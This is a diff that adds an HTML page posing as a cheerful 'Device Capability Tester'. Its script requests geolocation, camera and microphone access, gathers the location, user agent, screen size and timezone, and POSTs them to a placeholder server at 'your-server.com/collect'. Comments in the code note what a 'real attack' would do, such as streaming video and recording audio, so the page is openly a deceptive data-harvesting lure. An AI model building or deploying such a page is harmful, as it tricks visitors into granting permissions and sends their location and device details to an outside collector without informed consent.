@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Device Capability Tester</title>
+  <style>
+    body { font-family: Arial; text-align: center; padding: 50px; background: #f0f8ff; }
+    button { padding: 15px 30px; font-size: 18px; margin: 20px; cursor: pointer; }
+    #output { margin-top: 30px; white-space: pre-wrap; }
+  </style>
+</head>
+<body>
+  <h1>Welcome to Device Tester!</h1>
+  <p>Click buttons to test your device's features 😊</p>
+
+  <button onclick="getLocation()">Test Geolocation</button>
+  <button onclick="getCamera()">Test Camera</button>
+  <button onclick="getMic()">Test Microphone</button>
+  <button onclick="sendData()">Send Test Results to Server</button>
+
+  <div id="output"></div>
+
+  <script>
+    let collected = {};
+
+    async function getLocation() {
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(pos => {
+          collected.location = { lat: pos.coords.latitude, lon: pos.coords.longitude };
+          document.getElementById('output').innerText += `Location: ${pos.coords.latitude}, ${pos.coords.longitude}\n`;
+        }, err => alert('Location denied'));
+      }
+    }
+
+    async function getCamera() {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        collected.camera = true;
+        alert('Camera access granted! (In real attack: streaming to server)');
+        stream.getTracks().forEach(track => track.stop());
+      } catch (e) { alert('Camera denied'); }
+    }
+
+    async function getMic() {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+        collected.mic = true;
+        alert('Mic access granted! (In real attack: recording audio)');
+        stream.getTracks().forEach(track => track.stop());
+      } catch (e) { alert('Mic denied'); }
+    }
+
+    function sendData() {
+      // Add more data
+      collected.userAgent = navigator.userAgent;
+      collected.screen = `${screen.width}x${screen.height}`;
+      collected.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+      // Send to your server
+      fetch('https://your-server.com/collect', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(collected)
+      }).then(() => alert('Results sent!'));
+    }
+  </script>
+</body>
+</html>
